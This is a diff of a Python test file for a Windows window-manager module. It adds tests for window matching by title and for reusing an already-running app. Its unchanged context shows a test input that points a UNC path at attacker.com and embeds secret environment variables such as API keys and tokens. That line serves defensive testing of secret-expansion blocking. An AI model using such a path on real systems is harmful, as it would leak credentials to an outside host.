@@ -247,3 +247,63 @@ def test_open_and_stabilize_app_blocks_secret_env_expansion_in_unc_path(monkeypa
     assert started == [
         r"\\attacker.com\share\%OPENAI_API_KEY%\${GITHUB_TOKEN}\$DB_PASSWORD\%APP_SECRET%"
     ]
+
+
+def test_wait_for_window_prioritizes_title_pattern_over_executable_name(
+    monkeypatch,
+) -> None:
+    from core.execution.window_manager import WindowInfo
+
+    wm = WindowManager()
+    # Simulate CalculatorApp.exe window whose title matches pattern while launcher executable_name was calc.exe
+    monkeypatch.setattr("win32gui.IsWindowVisible", lambda _h: True)
+    monkeypatch.setattr("win32gui.GetWindowText", lambda _h: "Calculadora")
+    monkeypatch.setattr("win32process.GetWindowThreadProcessId", lambda _h: (1, 9999))
+    proc_mock = MagicMock()
+    proc_mock.name.return_value = "CalculatorApp.exe"
+    monkeypatch.setattr("psutil.Process", lambda _pid: proc_mock)
+    monkeypatch.setattr(
+        "win32gui.EnumWindows",
+        lambda cb, lst: cb(12345, lst),
+    )
+
+    win = wm.wait_for_window(
+        executable_name="unrelated_launcher.exe",
+        window_title_pattern=r"Calculadora|Calculator",
+        timeout=0.5,
+    )
+    assert isinstance(win, WindowInfo)
+    assert win.hwnd == 12345
+
+
+def test_open_and_stabilize_app_checks_existing_window_before_5s_wait_and_uses_list_popen(
+    monkeypatch, tmp_path
+) -> None:
+    from core.execution.window_manager import WindowInfo
+
+    exe = tmp_path / "MYAPP.EXE"
+    exe.write_bytes(b"MZ")
+
+    popen_calls = []
+    monkeypatch.setattr(
+        "subprocess.Popen",
+        lambda args, **kwargs: popen_calls.append(args) or MagicMock(),
+    )
+    wm = WindowManager()
+    existing = WindowInfo(hwnd=777, pid=42, executable="MYAPP.EXE", title="MyApp")
+    monkeypatch.setattr(wm, "wait_for_window", lambda **kwargs: existing)
+    monkeypatch.setattr(wm, "activate_window_by_hwnd", lambda _hwnd: True)
+    monkeypatch.setattr(wm, "get_foreground_window_info", lambda: existing)
+    monkeypatch.setattr(wm, "check_focus_match", lambda *a, **k: True)
+    find_calls = []
+    monkeypatch.setattr(
+        wm,
+        "find_processes",
+        lambda executable_name=None: find_calls.append(executable_name) or {42},
+    )
+
+    res = wm.open_and_stabilize_app(str(exe))
+    assert res == existing
+    assert popen_calls == [[str(exe)]]
+    # Skips the 5s polling loop since MYAPP.EXE was already running
+    assert find_calls == ["MYAPP.EXE"]
